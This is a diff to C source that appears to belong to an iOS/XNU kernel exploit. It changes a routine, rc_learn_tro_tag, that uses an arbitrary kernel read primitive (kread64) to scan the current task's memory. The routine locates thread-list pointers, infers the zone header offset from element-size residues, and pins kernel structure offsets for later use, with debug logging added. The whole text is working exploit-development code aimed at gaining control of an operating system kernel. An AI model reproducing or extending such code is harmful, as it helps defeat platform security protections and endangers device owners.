@@ -4942,6 +4942,7 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     // Pure reads of the task page; no deref.
     uint64_t selfTask = task_self();
     uint32_t chosenOff = 0;
+    uint32_t chosenHdr = krw_thread_zone_hdr;
     uint32_t chosenTT = off_thread_task_threads_next;
     int headCands = 0;
     uint32_t nearOff[4] = {0, 0, 0, 0};
@@ -4958,6 +4959,18 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
         uint64_t vals[121];
         for (int i = 0; i < 121; i++)
             vals[i] = kread64(selfTask + 0x40 + i * 8);
+        {
+            int nz = 0; uint64_t dv0 = 0, dv1 = 0, dv2 = 0;
+            for (int i = 0; i < 121; i++) if (vals[i]) {
+                if (nz == 0) dv0 = vals[i]; else if (nz == 1) dv1 = vals[i];
+                else if (nz == 2) dv2 = vals[i];
+                nz++;
+            }
+            printf("[td] d1a vals nz=%d v0=%#llx v1=%#llx v2=%#llx selfTask=%#llx\n",
+                   nz, (unsigned long long)dv0, (unsigned long long)dv1,
+                   (unsigned long long)dv2, (unsigned long long)selfTask);
+            fflush(stdout);
+        }
         for (int ti = 0; ti < 5; ti++) {
             uint32_t tt = ttCands[ti];
             for (int oi = 0; oi < 120; oi++) {
@@ -4967,10 +4980,14 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 uint64_t candN = (eN > tt) ? eN - tt : 0;
                 if (!candN) continue;
                 uint64_t poN = candN & 0x3fffULL;
-                if (poN < krw_thread_zone_hdr) continue;
-                uint64_t relN = poN - krw_thread_zone_hdr;
-                if ((relN % krw_thread_zone_elemsize) != 0) continue;
-                uint32_t idxN = (uint32_t)(relN / krw_thread_zone_elemsize);
+                // Solve hdr from residue instead of trusting the
+                // zoneprobe hdr field (#142): element bases satisfy
+                // po = hdr + idx*elem, so hdr == po % elem for every
+                // genuine candidate. Device 11:27: probe hdr=256 left
+                // zero candidates while cfgDiag showed a genuine
+                // thread at rem 0x3d0 -- hdr field or geometry differs.
+                uint32_t resN = (uint32_t)(poN % krw_thread_zone_elemsize);
+                uint32_t idxN = (uint32_t)(poN / krw_thread_zone_elemsize);
                 if (idxN >= krw_thread_zone_epp) continue;
                 if (nearCnt < 4) { nearOff[nearCnt] = off; nearIdx[nearCnt] = idxN; }
                 nearCnt++;
@@ -4978,10 +4995,8 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 uint64_t candP = (eP > tt) ? eP - tt : 0;
                 if (!candP) continue;
                 uint64_t poP = candP & 0x3fffULL;
-                if (poP < krw_thread_zone_hdr) continue;
-                uint64_t relP = poP - krw_thread_zone_hdr;
-                if ((relP % krw_thread_zone_elemsize) != 0) continue;
-                uint32_t idxP = (uint32_t)(relP / krw_thread_zone_elemsize);
+                if ((poP % krw_thread_zone_elemsize) != resN) continue;
+                uint32_t idxP = (uint32_t)(poP / krw_thread_zone_elemsize);
                 if (idxP >= krw_thread_zone_epp) continue;
                 headCands++;
                 if (hitCnt < 8) {
@@ -4990,7 +5005,8 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 }
                 hitCnt++;
                 if (headCands == 1) {
-                    chosenOff = off; chosenTT = tt;
+                    chosenOff = off; chosenTT = tt; chosenHdr = resN;
+                    samples[0].hdr = samples[1].hdr = resN;
                     samples[0].raw = vN; samples[0].elemCanon = candN;
                     samples[1].raw = vP; samples[1].elemCanon = candP;
                 }
@@ -5011,10 +5027,11 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             // so pin it too (rc_layout derives it the same way).
             off_task_threads_next = chosenOff;
             off_thread_task_threads_next = chosenTT;
+            krw_thread_zone_hdr = chosenHdr;
             off_thread_t_tro = chosenTT + 0x10;
         }
     }
-    printf("[td] d1b headOff=%x cands=%d tt=%x\n", chosenOff, headCands, chosenTT);
+    printf("[td] d1b headOff=%x cands=%d tt=%x hdr=%x\n", chosenOff, headCands, chosenTT, chosenHdr);
     fflush(stdout);
     usleep(30000);
     printf("[td] d1c near=%d o0=%x/%u o1=%x/%u o2=%x/%u o3=%x/%u\n",
